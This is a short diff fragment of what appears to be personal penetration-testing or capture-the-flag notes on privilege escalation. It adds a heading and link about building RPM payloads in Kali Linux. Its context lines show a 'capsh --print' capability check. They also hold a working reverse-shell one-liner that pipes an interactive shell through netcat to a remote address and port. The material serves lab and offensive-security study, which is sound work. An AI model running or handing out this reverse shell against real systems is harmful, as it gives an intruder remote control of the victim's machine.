@@ -128,3 +128,6 @@ echo "rm /tmp/g;mkfifo /tmp/g;cat /tmp/g|sh -i 2>&1|nc 10.10.16.6 4244 >/tmp/g" 
 ```
 capsh --print
 ```
+
+# RPM payloads
+https://medium.com/@klockw3rk/privilege-escalation-how-to-build-rpm-payloads-in-kali-linux-3a61ef61e8b2
